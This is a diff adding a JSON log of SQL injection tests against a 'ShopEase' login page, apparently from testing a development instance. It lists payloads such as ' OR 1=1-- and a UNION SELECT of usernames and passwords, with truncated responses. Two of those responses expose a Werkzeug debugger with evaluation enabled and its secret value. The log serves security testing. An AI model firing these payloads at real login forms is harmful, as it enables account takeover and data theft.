@@ -1,0 +1,42 @@
+[
+  {
+    "payload": "admin' OR '1'='1",
+    "status_code": 200,
+    "location": null,
+    "set_cookie": true,
+    "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Login | ShopEase</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n        <div class=\"flash-message error\">Invalid username or password.</div>\n        \n        \n        \n\n        \n\n<section class=\"auth-section\">\n    <div class=\"auth-card\">\n        <sp",
+    "response_length": 1000
+  },
+  {
+    "payload": "' OR 1=1--",
+    "status_code": 200,
+    "location": null,
+    "set_cookie": true,
+    "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Login | ShopEase</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n        <div class=\"flash-message error\">Invalid username or password.</div>\n        \n        \n        \n\n        \n\n<section class=\"auth-section\">\n    <div class=\"auth-card\">\n        <sp",
+    "response_length": 1000
+  },
+  {
+    "payload": "admin' AND '1'='1",
+    "status_code": 200,
+    "location": null,
+    "set_cookie": true,
+    "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Login | ShopEase</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n        <div class=\"flash-message error\">Invalid username or password.</div>\n        \n        \n        \n\n        \n\n<section class=\"auth-section\">\n    <div class=\"auth-card\">\n        <sp",
+    "response_length": 1000
+  },
+  {
+    "payload": "admin' UNION SELECT username, password FROM users--",
+    "status_code": 500,
+    "location": null,
+    "set_cookie": false,
+    "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"A6POFsxa9WUYdktMyjaM\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.OperationalError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3",
+    "response_length": 1000
+  },
+  {
+    "payload": "admin' /* comment */",
+    "status_code": 500,
+    "location": null,
+    "set_cookie": false,
+    "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.OperationalError: unrecognized token: &#34;&#39;&#34;\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"A6POFsxa9WUYdktMyjaM\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.OperationalError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.OperationalError: unrecognized token: &#34;&#39;&#34;\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-2033613445440\">\n  <h4>File <cite class=\"filename\">\"C:\\Use",
+    "response_length": 1000
+  }
+]
